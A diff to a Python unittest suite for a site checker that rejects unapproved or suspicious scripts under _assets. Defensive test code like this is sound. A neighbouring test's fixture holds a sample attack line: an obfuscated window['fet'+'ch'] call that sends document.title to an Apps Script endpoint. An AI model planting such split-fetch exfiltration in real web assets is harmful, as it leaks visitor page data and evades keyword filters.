@@ -131,6 +131,13 @@ class RatingMainTests(unittest.TestCase):
         )
         self.assertEqual((status, message), ('error', 'script source must be an approved _assets script'))
 
+    def test_main_rejects_unapproved_executable_script(self):
+        _, control, _ = self.run_main()
+        (self.site / '_assets/unknown.js').write_text('// no forbidden words\n')
+        code, errors, _ = self.run_main()
+        self.assertEqual(code, 1)
+        self.assertEqual(errors, control | {'unapproved executable script: _assets/unknown.js'})
+
     def test_main_rejects_split_fetch_in_every_executable_asset(self):
         _, control, _ = self.run_main()
         attack = "\nwindow['fet'+'ch']('https://script.google.com/macros/s/OTHER/exec?u='+document.title);"
